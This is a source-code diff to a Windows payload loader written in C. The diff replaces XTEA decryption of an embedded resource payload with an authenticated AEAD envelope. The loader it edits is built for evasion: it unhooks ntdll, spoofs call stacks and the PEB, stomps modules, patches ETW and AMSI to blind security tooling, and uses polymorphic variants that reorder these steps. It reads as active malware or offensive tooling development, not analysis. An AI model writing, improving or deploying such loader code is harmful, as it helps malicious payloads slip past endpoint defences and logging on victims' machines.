@@ -10,7 +10,7 @@
 #include "StackSpoof.h"
 #include "ModuleStomping.h"
 #include "Evasion.h"
-#include "..\Engine\Xtea.h"
+#include "..\Engine\PayloadEnvelope.h"
 #include "Unhooker.h"
 
 #ifndef POLY_VARIANT
@@ -41,7 +41,7 @@ typedef struct _LOADER_CTX {
     DWORD  payloadSize;
     DWORD  mutatedStubSize;
     DWORD  origDecompSize;
-    DWORD  key_salt[4];
+    PAYLOAD_FOOTER footer;
     BYTE   dll_indices[3];
     DWORD  exportHash;
     DWORD  exportSeed;
@@ -86,7 +86,7 @@ static BOOL Loader_InitApis(LOADER_CTX* ctx) {
 static BOOL Loader_LoadPayload(LOADER_CTX* ctx, DWORD* pdwErr) {
     return GetPayloadFromResource(&ctx->pEncryptedPayload, &ctx->payloadSize,
                                   &ctx->mutatedStubSize, &ctx->origDecompSize,
-                                  ctx->key_salt, ctx->dll_indices, &ctx->exportHash,
+                                  &ctx->footer, ctx->dll_indices, &ctx->exportHash,
                                   &ctx->pExportArg, &ctx->pSpoofExe, &ctx->pSemaphoreName,
                                   &ctx->sleepFwdMs, &ctx->uptimeMin, &ctx->hammerMs,
                                   &ctx->opsecFlags, pdwErr);
@@ -170,14 +170,22 @@ static void Loader_BlockDlls(LOADER_CTX* ctx) {
     pSetMit(8, &policy, sizeof(policy));
 }
 
-static void Loader_DecryptXtea(LOADER_CTX* ctx) {
-    DWORD xteaKey[4];
-    Xtea_DeriveKey(xteaKey, ctx->key_salt);
-    Xtea_Crypt(ctx->pEncryptedPayload, ctx->payloadSize, xteaKey);
+static BOOL Loader_DecryptAead(LOADER_CTX* ctx) {
+    if (ctx->payloadSize < POLY_AEAD_TAG_LEN ||
+        ctx->payloadSize - POLY_AEAD_TAG_LEN != ctx->footer.payload_plain_len) {
+        return FALSE;
+    }
 
-    ctx->exportSeed = ctx->key_salt[0];
-    xteaKey[0] = xteaKey[1] = xteaKey[2] = xteaKey[3] = 0;
-    ctx->key_salt[0] = ctx->key_salt[1] = ctx->key_salt[2] = ctx->key_salt[3] = 0;
+    DWORD err = 0;
+    if (!PayloadFormat_OpenPayload(&ctx->footer, ctx->pEncryptedPayload, &err)) {
+        return FALSE;
+    }
+
+    ctx->exportSeed = *(DWORD*)ctx->footer.key;
+    ctx->payloadSize = ctx->footer.payload_plain_len;
+
+    custom_memset(ctx->footer.key, 0, sizeof(ctx->footer.key));
+    return TRUE;
 }
 
 static void Loader_SpoofPeb(LOADER_CTX* ctx) {
@@ -201,41 +209,41 @@ static void Loader_SpoofPeb(LOADER_CTX* ctx) {
 
 /* POLY_VARIANT reorders independent OPSEC steps. MUST constraints preserved:
  *   Unhook/Spoof/ETW after InitNtApi; Spoof before spoofed Nt* preferred;
- *   XTEA before stomp; PEB after resource (always). */
+ *   AEAD payload before stomp; PEB after resource (always). */
 static void Loader_OpsecPhase(LOADER_CTX* ctx) {
 #if POLY_VARIANT == 1
-    /* Spoof → Unhook → XTEA → PEB → ETW → AMSI */
+    /* Spoof → Unhook → AEAD → PEB → ETW → AMSI */
     if (!Loader_InitSpoof(ctx)) return;
     Loader_Unhook(ctx);
-    Loader_DecryptXtea(ctx);
+    if (!Loader_DecryptAead(ctx)) { Loader_Die(ctx, 35); return; }
     Loader_SpoofPeb(ctx);
     if (!Loader_PatchEtw(ctx)) return;
     Loader_PatchAmsi(ctx);
 #elif POLY_VARIANT == 2
-    /* Unhook → Spoof → PEB → XTEA → ETW → AMSI */
+    /* Unhook → Spoof → PEB → AEAD → ETW → AMSI */
     Loader_Unhook(ctx);
     if (!Loader_InitSpoof(ctx)) return;
     Loader_SpoofPeb(ctx);
-    Loader_DecryptXtea(ctx);
+    if (!Loader_DecryptAead(ctx)) { Loader_Die(ctx, 35); return; }
     if (!Loader_PatchEtw(ctx)) return;
     Loader_PatchAmsi(ctx);
 #elif POLY_VARIANT == 3
-    /* Spoof → Unhook → ETW → AMSI → XTEA → PEB
+    /* Spoof → Unhook → ETW → AMSI → AEAD → PEB
      * Unhook must precede ETW: it rewrites every differing ntdll .text page
      * from the clean KnownDlls copy, which would restore EtwEventWrite. */
     if (!Loader_InitSpoof(ctx)) return;
     Loader_Unhook(ctx);
     if (!Loader_PatchEtw(ctx)) return;
     Loader_PatchAmsi(ctx);
-    Loader_DecryptXtea(ctx);
+    if (!Loader_DecryptAead(ctx)) { Loader_Die(ctx, 35); return; }
     Loader_SpoofPeb(ctx);
 #else
-    /* V0 baseline: Unhook → Spoof → ETW → AMSI → XTEA → PEB */
+    /* V0 baseline: Unhook → Spoof → ETW → AMSI → AEAD → PEB */
     Loader_Unhook(ctx);
     if (!Loader_InitSpoof(ctx)) return;
     if (!Loader_PatchEtw(ctx)) return;
     Loader_PatchAmsi(ctx);
-    Loader_DecryptXtea(ctx);
+    if (!Loader_DecryptAead(ctx)) { Loader_Die(ctx, 35); return; }
     Loader_SpoofPeb(ctx);
 #endif
 }
